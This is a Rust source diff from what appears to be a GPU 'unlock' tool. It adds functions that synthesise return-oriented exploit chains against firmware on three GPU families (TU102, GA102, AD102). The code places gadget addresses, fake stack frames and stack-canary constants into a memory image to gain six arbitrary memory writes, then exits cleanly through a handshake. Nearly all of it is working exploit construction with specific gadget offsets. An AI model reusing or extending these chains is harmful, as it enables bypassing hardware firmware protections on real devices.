@@ -465,6 +465,183 @@ pub fn synth_ad102(writes: &[(u32, u32)], marker: u32) -> Vec<u8> {
     p
 }
 
+// ---- The recipes.c six-write grammar (2026-11-30) -------------------
+// Petri Krohn's direct-entry six-write chains (gpu-unlock
+// kernel/gpu_unlock/recipes.c), replay-verified END-TO-END on the pinned
+// 610.x assets for all three families (tests/recipes6_probe.rs): the
+// entry rides the stock $r3-form epilogue pop (entry frame: r3 = canary
+// ptr, r1 = V1 @-0x10, r0 = A1 @-0xC, pc = the body route @+0x14), the
+// write body is re-entered at its canary-save prologue (A/V delivered
+// via r0/r1, the parameter shuffle skipped; the body saves r9 - the
+// fill/canary constant on the real flow - into the frame's canary slot,
+// so the uniformity check passes structurally), and the writer tail
+// self-delivers the next frame's A/V at a 0x18 stride - one 0x18 frame
+// per write, no popper/token/form gadgets. In-window capacity exactly
+// 6 (frame 7 would need 0x1000c > DMEM top). FIELD-UNPROVEN: replay
+// (interp) green on all three families, no silicon round yet; the
+// per-family entry epilogue addresses below are this build's
+// (recipes.c's published 0x686 does not decode here).
+
+/// Capacity of the six-write grammar: exactly six write frames fit
+/// between the entry frame and the DMEM top.
+pub const SIX_MAX_WRITES: usize = 6;
+
+/// Pad a write chain to the six frame slots by repeating the last entry
+/// (the kmod batching semantic: the driver "repeats the last entry to
+/// fill" each six-frame launch).
+pub fn six_pad(writes: &[(u32, u32)]) -> [(u32, u32); SIX_MAX_WRITES] {
+    assert!(
+        !writes.is_empty() && writes.len() <= SIX_MAX_WRITES,
+        "the six-write grammar takes 1..=6 writes (got {})",
+        writes.len()
+    );
+    let last = *writes.last().unwrap();
+    let mut w = [(0u32, 0u32); SIX_MAX_WRITES];
+    for (i, slot) in w.iter_mut().enumerate() {
+        *slot = writes.get(i).copied().unwrap_or(last);
+    }
+    w
+}
+
+/// TU102 six-write chain (entry = writer tail 0x10ff at sp=0xff38,
+/// body = 0x10b9 - the TU body saves r9 into the frame canary slot and
+/// checks it against [0x6140], so the fill carries the canary constant
+/// 0x4a7 - byte-identical to the field-proven stock golden (b0ec9029)
+/// AND the recipes.c upstream; 0xcbd is the cmp50 STOCKFLOW grammar's
+/// constant, a different construction; completion = 0x6521 SE/CSB
+/// handshake -> 0x7f27 -> 0xccb -> 0x7ea4 clean handoff exit).
+/// FIELD-UNPROVEN: the 2026-11-30 first silicon round (0a7bfc34, fill
+/// 0xcbd by mistake) spun without firing write-1 - the fill constant is
+/// the leading suspect for that failure.
+pub fn synth_six_tu102(writes: &[(u32, u32)]) -> Vec<u8> {
+    let writes = six_pad(writes);
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = 0x4A7u32.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "six-tu102 word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    put(0x1100, 7);
+    put(0xF938, 0x6140); // entry r3 = canary ptr
+    put(0xF94C, 0x10B9); // entry pc -> write body
+    for k in 0..5u32 {
+        let base = 0xF950 + 0x18 * k;
+        put(base, 0x6140); // frame k: r3
+        put(base + 0x14, 0x10B9); // frame k: ret -> write body
+    }
+    put(0xF9C8, 0x6140); // frame 6: r3
+    put(0xF9D4, 3); // frame 6: r0 = 3 for 0xccb
+    put(0xF9DC, 0x6521); // frame 6: ret -> SE/CSB handshake
+    put(0xF9E0, 0x7F27); // cleanup gadget
+    put(0xF9EC, 0x0CCB); // cleanup: final pass
+    put(0xF9F0, 0x7EA4); // HS clean handoff exit
+    // slots: write-1 rides the entry pop, frames 1..5 carry 2..6
+    put(0xF940, writes[0].1); // entry r1 = V1
+    put(0xF944, writes[0].0); // entry r0 = A1
+    for k in 1..6usize {
+        let base = 0xF950 + 0x18 * (k as u32 - 1);
+        put(base + 8, writes[k].1); // r1 = V_{k+1}
+        put(base + 0xC, writes[k].0); // r0 = A_{k+1}
+    }
+    p
+}
+
+/// GA102 six-write chain (fill 0x19c, entry = the $r3 epilogue 0x1156
+/// at sp=0xff3c - the published 0x686 does not decode in this build,
+/// body = 0x1110, completion = 0x576b SE/CSB handshake -> 0x84c8 ->
+/// 0xd52 -> 0x81ee clean exit).
+pub fn synth_six_ga102(writes: &[(u32, u32)]) -> Vec<u8> {
+    let writes = six_pad(writes);
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = GA_FILL.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "six-ga102 word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    put(0x1100, 7);
+    put(0xF93C, 0x6140); // entry r3 = canary ptr
+    put(0xF950, 0x1110); // entry pc -> write body
+    for k in 0..5u32 {
+        let base = 0xF954 + 0x18 * k;
+        put(base, 0x6140); // frame k: r3
+        put(base + 0x14, 0x1110); // frame k: ret -> write body
+    }
+    put(0xF9CC, 0x6140); // frame 6: r3 (unused by cleanup)
+    put(0xF9D8, 3); // frame 6: r0 = 3 for 0xd52
+    put(0xF9E0, 0x576B); // frame 6: ret -> SE/CSB handshake
+    put(0xF9E4, 0x84C8); // cleanup: r10 = r0 = 3, ret 0xd52
+    put(0xF9F0, 0x0D52); // cleanup: final pass
+    put(0xF9F4, 0x81EE); // HS clean exit
+    put(0xF944, writes[0].1); // entry r1 = V1
+    put(0xF948, writes[0].0); // entry r0 = A1
+    for k in 1..6usize {
+        let base = 0xF954 + 0x18 * (k as u32 - 1);
+        put(base + 8, writes[k].1); // r1 = V_{k+1}
+        put(base + 0xC, writes[k].0); // r0 = A_{k+1}
+    }
+    p
+}
+
+/// AD102 six-write chain (fill 0x19c, entry = writer tail 0x25c4 at
+/// sp=0xff3c - the published 0x1e02 is a $r6-form popper in this build,
+/// body = 0x257e (the fwmap mapping, instruction-level 1:1 with the
+/// GA102 body), canary ptr 0x5f50, completion = the stock marker exit
+/// 0x7a02 (r10 <- r0) -> 0x31b5 (mailbox publish) -> 0x771e clean
+/// exit; pair with the stock marker 0x67b00001).
+pub fn synth_six_ad102(writes: &[(u32, u32)]) -> Vec<u8> {
+    let writes = six_pad(writes);
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = AD_FILL.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "six-ad102 word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    put(0x1100, 7);
+    put(0xF93C, 0x5F50); // entry r3 = canary ptr
+    put(0xF950, 0x257E); // entry pc -> write body
+    for k in 0..5u32 {
+        let base = 0xF954 + 0x18 * k;
+        put(base, 0x5F50); // frame k: r3
+        put(base + 0x14, 0x257E); // frame k: ret -> write body
+    }
+    put(0xF9CC, 0x5F50); // frame 6: r3
+    put(0xF9D8, MARKER_AD102); // frame 6: r0 = completion marker
+    put(0xF9E0, 0x7A02); // frame 6: ret -> marker gadget
+    put(0xF9EC, 0x31B5); // marker gadget: publish I[0x1000]
+    put(0xF9F0, 0x771E); // HS clean exit
+    put(0xF944, writes[0].1); // entry r1 = V1
+    put(0xF948, writes[0].0); // entry r0 = A1
+    for k in 1..6usize {
+        let base = 0xF954 + 0x18 * (k as u32 - 1);
+        put(base + 8, writes[k].1); // r1 = V_{k+1}
+        put(base + 0xC, writes[k].0); // r0 = A_{k+1}
+    }
+    p
+}
+
+/// The six-write dispatcher (`--gate six`): per-family synthesis of the
+/// recipes.c direct-entry grammar.
+pub fn synth_six(family: &str, writes: &[(u32, u32)]) -> Vec<u8> {
+    match family {
+        "tu102" => synth_six_tu102(writes),
+        "ga102" => synth_six_ga102(writes),
+        "ad102" => synth_six_ad102(writes),
+        other => panic!("six-write grammar is not defined for family '{other}'"),
+    }
+}
+
 /// All supported families (single source for CLI validation and tests).
 /// The CMP50 stockflow construction, recovered from their GPL-2.0 driver
 /// patch (reference/cmp50hx-unlock, 01-cmp50-stockflow.patch) and FIELD-PROVEN
